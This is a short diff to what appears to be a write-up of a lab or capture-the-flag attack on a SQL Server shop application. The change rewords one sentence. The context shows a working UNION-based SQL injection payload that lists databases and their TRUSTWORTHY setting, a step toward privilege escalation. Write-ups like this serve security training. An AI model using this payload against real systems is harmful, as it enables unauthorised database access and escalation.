@@ -275,7 +275,7 @@ This shows me `TRUSTWORTHY` is on in both `GearVaultShop` and `msdb`
 ' UNION SELECT '1',(SELECT name+':'+CAST(is_trustworthy_on AS VARCHAR(1))+',' FROM sys.databases FOR XML PATH('')),'3','4','5','6' -- -
 ```
 
-I now need to get the owners of these databases i am trustworthy on
+I now need to get the owners of these databases that have the trustworthy bit set
 
 ![](Pasted%20image%2020261203191843.png)
 
